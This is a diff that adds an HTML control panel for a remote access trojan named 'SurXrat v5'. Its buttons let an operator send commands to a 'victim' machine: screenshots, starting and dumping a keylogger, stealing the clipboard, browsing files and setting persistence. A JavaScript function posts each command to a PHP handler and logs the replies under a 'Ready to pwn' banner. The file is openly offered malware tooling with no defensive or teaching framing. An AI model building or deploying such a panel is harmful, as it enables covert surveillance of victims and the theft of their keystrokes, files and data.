@@ -1,0 +1,87 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <title>SurXrat v5 - Web Admin Panel</title>
+    <style>
+        body {
+            background: #0a0a0a;
+            color: #00ff00;
+            font-family: 'Courier New', monospace;
+            text-align: center;
+            padding: 50px;
+        }
+        .container {
+            background: #1a1a1a;
+            padding: 30px;
+            border-radius: 10px;
+            width: 400px;
+            margin: auto;
+            border: 2px solid #00ff00;
+            box-shadow: 0 0 20px #00ff00;
+        }
+        input, button {
+            background: #000;
+            border: 1px solid #00ff00;
+            color: #00ff00;
+            padding: 10px;
+            margin: 10px;
+            width: 90%;
+            font-family: monospace;
+        }
+        button {
+            cursor: pointer;
+            background: #00ff00;
+            color: #000;
+            font-weight: bold;
+        }
+        button:hover {
+            background: #00cc00;
+        }
+        .log {
+            text-align: left;
+            background: #000;
+            padding: 10px;
+            margin-top: 20px;
+            max-height: 300px;
+            overflow-y: auto;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>🔥 SurXrat v5 Web Admin 🔥</h2>
+        <input type="text" id="target_id" placeholder="Target ID (default: victim1)">
+        <button onclick="sendCommand('screenshot')">📸 Screenshot</button>
+        <button onclick="sendCommand('keylog_start')">⌨️ Start Keylogger</button>
+        <button onclick="sendCommand('keylog_dump')">📄 Dump Keylog</button>
+        <button onclick="sendCommand('clipboard')">📋 Get Clipboard</button>
+        <button onclick="sendCommand('files')">📁 File Manager</button>
+        <button onclick="sendCommand('persist')">💀 Persistence</button>
+        <button onclick="sendCommand('exit')">❌ Exit</button>
+        <div class="log" id="log">
+            [*] Ready to pwn...
+        </div>
+    </div>
+
+    <script>
+        function sendCommand(cmd) {
+            let target = document.getElementById('target_id').value || 'victim1';
+            let logDiv = document.getElementById('log');
+            logDiv.innerHTML += `\n[>] Sending: ${cmd} to ${target}`;
+            
+            fetch('handler.php', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/x-www-form-urlencoded'},
+                body: `target=${target}&cmd=${cmd}`
+            })
+            .then(res => res.text())
+            .then(data => {
+                logDiv.innerHTML += `\n[<] Response: ${data.substring(0, 200)}`;
+                logDiv.scrollTop = logDiv.scrollHeight;
+            })
+            .catch(err => logDiv.innerHTML += `\n[!] Error: ${err}`);
+        }
+    </script>
+</body>
+</html>
